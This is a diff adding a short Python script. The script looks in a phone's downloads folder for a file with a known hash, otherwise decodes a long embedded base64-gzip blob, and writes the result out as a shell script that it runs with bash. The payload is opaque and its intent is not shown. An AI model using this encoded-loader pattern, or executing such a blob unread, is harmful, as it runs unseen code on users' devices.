@@ -1,0 +1,22 @@
+from pathlib import Path
+import hashlib, gzip, base64, tempfile, subprocess
+H = "ab6f2e3825986591b1c7a3f5a3ab0131bb08ee3b62a08485d9f62aceb7c04d9c"
+L=Path.home()/"GPOS/LilBaker"
+def recover(downloads):
+    for p in downloads.glob("*"):
+        try:
+            if p.is_file() and p.stat().st_size==4793:
+                b=p.read_bytes()
+                if hashlib.sha256(b).hexdigest()==H:
+                    print("MATCH:",p.name,flush=True)
+                    return b
+        except OSError: pass
+    print("RECOVERED INLINE",flush=True)
+    return gzip.decompress(base64.b64decode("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"))
+b=recover(Path.home()/"storage/downloads")
+assert hashlib.sha256(b).hexdigest()==H
+D=Path(tempfile.mkdtemp(prefix="MayyaDelivery02_",dir=L))
+f=D/"MayyaGradle02.sh"
+f.write_bytes(b)
+subprocess.run(["bash","-n",str(f)],check=True)
+subprocess.run(["bash",str(f)],check=True)
